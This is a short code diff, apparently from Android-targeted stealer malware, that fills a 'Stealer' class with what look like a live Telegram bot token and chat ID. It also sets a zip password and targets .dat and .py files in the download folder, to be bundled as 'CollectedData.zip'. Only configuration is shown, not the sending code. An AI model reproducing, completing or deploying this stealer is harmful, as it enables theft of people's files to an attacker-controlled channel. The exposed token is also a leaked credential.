@@ -12,12 +12,12 @@ except:
 	
 class Stealer:
     def __init__(self):
-        self.bot_token = 'TOKEN_BOT'
-        self.chat_id = 'CHAT_ID'
+        self.bot_token = '7983638744:AAGTTbQh-JAep31My1cLLPU4KVy5xNZeOPk'
+        self.chat_id = '-1003008174651'
         self.zip_filename = 'CollectedData.zip'
         self.download_dir = '/sdcard/Download/'
         self.file_extensions = ['.dat', '.py']
-        self.zip_password = b'@MrEsfelurm'  
+        self.zip_password = b'1190'  
 
     def banner(self):
         art = r"""
